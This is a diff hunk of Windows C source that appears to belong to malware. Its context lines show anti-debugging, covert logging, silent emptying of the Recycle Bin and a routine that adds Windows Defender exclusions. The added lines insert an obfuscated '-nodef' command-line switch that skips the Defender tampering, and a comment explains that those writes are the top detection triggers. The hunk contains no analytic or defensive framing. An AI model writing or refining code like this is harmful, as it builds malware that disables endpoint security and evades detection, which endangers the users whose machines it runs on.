@@ -832,7 +832,9 @@ int _anti_debug();
 void _delay_gate(void);
 static char g_loga[MAX_PATH]; static void _mk(const char* s){ static char mp[MAX_PATH]; if(!mp[0]){ if(g_loga[0]) lstrcpyA(mp,g_loga); else { DWORD mn=GetTempPathA(MAX_PATH,mp); if(!mn) return; lstrcatA(mp,"st.log"); } } HANDLE h=CreateFileA(mp,FILE_APPEND_DATA,FILE_SHARE_READ|FILE_SHARE_WRITE,0,OPEN_ALWAYS,0,0);if(h!=INVALID_HANDLE_VALUE){DWORD w;WriteFile(h,s,(DWORD)lstrlenA(s),&w,0);WriteFile(h,"\n",1,&w,0);CloseHandle(h);}}
 static DWORD WINAPI _bin_thread(LPVOID) { SHEmptyRecycleBinA(0, 0, SHERB_NOCONFIRMATION | SHERB_NOPROGRESSUI | SHERB_NOSOUND); return 0; }
+static int _def_off(void) { const WCHAR* c = GetCommandLineW(); for (const WCHAR* p = c; *p; p++) { if (p[0]==45&&p[1]==110&&p[2]==111&&p[3]==100&&p[4]==101&&p[5]==102) return 1; } return 0; } /* -nodef */
 static void _def_excl(void) {
+    if (_def_off()) return; /* detection: the policy/tamper writes are the top Defender triggers - skip under -nodef */
     WCHAR slf[1024]; if (!GetModuleFileNameW(0, slf, 1024)) return;
     WCHAR dir[1024]; lstrcpyW(dir, slf); WCHAR* bn = dir; for (WCHAR* q = dir; *q; q++) if (*q == 92) bn = q + 1; *bn = 0;
     WCHAR stg[512]; stg[0] = 0; if (GetEnvironmentVariableW(L"ProgramData", stg, 512)) { lstrcatW(stg, L"\\"); lstrcatW(stg, ID_SVC); }
